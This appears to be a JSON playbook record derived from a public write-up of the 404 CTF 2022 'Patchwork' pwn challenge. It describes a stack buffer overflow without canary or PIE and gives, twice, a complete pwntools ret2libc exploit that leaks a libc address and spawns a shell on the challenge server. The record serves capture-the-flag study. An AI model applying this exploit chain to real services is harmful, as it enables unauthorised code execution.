@@ -1,0 +1,126 @@
+{
+  "id": "apoirrier-ctfs-writeups-patchwork-e0e9420",
+  "technique_id": "TECH-D80902D64FDDF92E",
+  "name": "Patchwork",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "404 CTF 2022",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Reversons le binaire avec Ghidra, la fonction main est la suivante : On remarque un buffer overflow sur local_48: on peut entrer 0x78 caractères mais le buffer n'en fait que 56. Contrairement au challenge SansProtection, cette fois ci des protections sont présentes: Heureusement pour nous, pas de canary ni PIE, donc on va pouvoir effectuer un ret2libc.",
+  "concept": "Reproduce the documented solution for Patchwork and recover the flag.",
+  "objective": "Reproduce the documented solution for Patchwork and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Solution"
+  ],
+  "flag_method": {
+    "method": "The write-up states: Flag : ``",
+    "location": "solution text",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "source": {
+    "repository": "apoirrier/CTFs-writeups",
+    "url": "https://github.com/apoirrier/CTFs-writeups/blob/ca4b7ee66fa70e0d950b4923dc32d0c40fba4adc/404CTF2022/Pwn/Patchwork.md",
+    "author": "apoirrier",
+    "license": "not stated",
+    "path": "404CTF2022/Pwn/Patchwork.md",
+    "commit": "ca4b7ee66fa70e0d950b4923dc32d0c40fba4adc",
+    "retrieved_at": "2026-11-23T21:43:55.058348+00:00",
+    "content_sha256": "dd22df143d3d9a04599c8368578c15dddb275e958f82e22bc953a05a53227dc7",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "50c5c227e1ebcdf3782b79b546dbf3013c0449c2b3fb0879d8afbc7e9e227d1d",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "2",
+    "source_urls": [
+      "https://github.com/apoirrier/CTFs-writeups/blob/ca4b7ee66fa70e0d950b4923dc32d0c40fba4adc/404CTF2022/Pwn/Patchwork.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/apoirrier/CTFs-writeups/blob/ca4b7ee66fa70e0d950b4923dc32d0c40fba4adc/404CTF2022/Pwn/Patchwork.md"
+  ],
+  "source_repository": "apoirrier/CTFs-writeups",
+  "author": "apoirrier",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-23T21:43:55.058397+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+  "when": {
+    "signals": [
+      "Patchwork",
+      "buffer_overflow",
+      "404 CTF 2022"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution",
+      "action": "Le code suivant permet d'effectuer l'attaque: Flag :",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\nfrom pwn import *\n\n## Launching the program (remote, local or with GDB)\nelf = ELF(\"./recrutement\")\nrop = ROP(elf)\nlibc = ELF(\"libc.so.6\")\n\ncontext.binary = elf\naddr = \"challenge.404ctf.fr\"\nport = 30690\n\ndef conn():\n    if args.LOCAL:\n        if args.GDB:\n            r = process([\"gdb\", elf.path])\n            r.recvuntil(b\"gef\\xe2\\x9e\\xa4\")\n            r.sendline(b\"r\")\n        else:\n            r = process([elf.path])\n    else:\n        r = remote(addr, port)\n\n    return r\n\n# OFFSET needed to overflow the buffer until the saved rip\nOFFSET = b\"a\" * (56 + 8 + 8)\n\n# address of MAIN\nMAIN = elf.symbols['main']\n\ndef get_addr(sh, func_name):\n    PUTS_PLT = elf.plt['puts']\n    POP_RDI = (rop.find_gadget(['pop rdi', 'ret']))[0]\n    RET = (rop.find_gadget(['ret']))[0]\n    FUNC_GOT = elf.got[func_name]\n    print(func_name + \" GOT @ \" + hex(FUNC_GOT))\n    \n    payload = OFFSET + p64(POP_RDI) + p64(FUNC_GOT) + p64(PUTS_PLT) + p64(RET) + p64(MAIN) \n    sh.sendline(payload)\n    sh.recvline()\n\n    recv = sh.recvline().strip()\n    leak = u64(recv.ljust(8, \"\\x00\".encode()))\n    print(\"Leaked libc address,  \"+func_name+\": \"+ hex(leak))\n    libc.address = leak - libc.symbols[func_name]\n    \n    return leak\n\ndef launch_shell(sh):\n    SYSTEM = libc.symbols[\"system\"]\n    BINSH = next(libc.search(b\"/bin/sh\"))\n    POP_RDI = (rop.find_gadget(['pop rdi', 'ret']))[0]\n    \n    payload = OFFSET + p64(POP_RDI) + p64(BINSH) + p64(SYSTEM)\n    sh.sendline(payload)\n\ndef main():\n    r = conn()\n    r.recvuntil(b\"profession :\\n\")\n    r.sendline(b\"scientifique\")\n    r.recvuntil(b\"candidature :\\n\")\n    \n    get_addr(r, \"puts\")\n    r.recvuntil(b\"profession :\\n\")\n    r.sendline(b\"scientifique\")\n    r.recvuntil(b\"candidature :\\n\")\n    \n\n    launch_shell(r)\n\n    r.interactive()\n\nif __name__ == \"__main__\":\n    main()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution",
+      "action": "Le code suivant permet d'effectuer l'attaque: Flag :",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\nfrom pwn import *\n\n## Launching the program (remote, local or with GDB)\nelf = ELF(\"./recrutement\")\nrop = ROP(elf)\nlibc = ELF(\"libc.so.6\")\n\ncontext.binary = elf\naddr = \"challenge.404ctf.fr\"\nport = 30690\n\ndef conn():\n    if args.LOCAL:\n        if args.GDB:\n            r = process([\"gdb\", elf.path])\n            r.recvuntil(b\"gef\\xe2\\x9e\\xa4\")\n            r.sendline(b\"r\")\n        else:\n            r = process([elf.path])\n    else:\n        r = remote(addr, port)\n\n    return r\n\n# OFFSET needed to overflow the buffer until the saved rip\nOFFSET = b\"a\" * (56 + 8 + 8)\n\n# address of MAIN\nMAIN = elf.symbols['main']\n\ndef get_addr(sh, func_name):\n    PUTS_PLT = elf.plt['puts']\n    POP_RDI = (rop.find_gadget(['pop rdi', 'ret']))[0]\n    RET = (rop.find_gadget(['ret']))[0]\n    FUNC_GOT = elf.got[func_name]\n    print(func_name + \" GOT @ \" + hex(FUNC_GOT))\n    \n    payload = OFFSET + p64(POP_RDI) + p64(FUNC_GOT) + p64(PUTS_PLT) + p64(RET) + p64(MAIN) \n    sh.sendline(payload)\n    sh.recvline()\n\n    recv = sh.recvline().strip()\n    leak = u64(recv.ljust(8, \"\\x00\".encode()))\n    print(\"Leaked libc address,  \"+func_name+\": \"+ hex(leak))\n    libc.address = leak - libc.symbols[func_name]\n    \n    return leak\n\ndef launch_shell(sh):\n    SYSTEM = libc.symbols[\"system\"]\n    BINSH = next(libc.search(b\"/bin/sh\"))\n    POP_RDI = (rop.find_gadget(['pop rdi', 'ret']))[0]\n    \n    payload = OFFSET + p64(POP_RDI) + p64(BINSH) + p64(SYSTEM)\n    sh.sendline(payload)\n\ndef main():\n    r = conn()\n    r.recvuntil(b\"profession :\\n\")\n    r.sendline(b\"scientifique\")\n    r.recvuntil(b\"candidature :\\n\")\n    \n    get_addr(r, \"puts\")\n    r.recvuntil(b\"profession :\\n\")\n    r.sendline(b\"scientifique\")\n    r.recvuntil(b\"candidature :\\n\")\n    \n\n    launch_shell(r)\n\n    r.interactive()\n\nif __name__ == \"__main__\":\n    main()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "netcat",
+    "python",
+    "pwntools",
+    "gdb",
+    "ghidra"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-23T21:43:55.065039+00:00",
+  "updated_at": "2026-11-25T16:19:41.697716+00:00"
+}
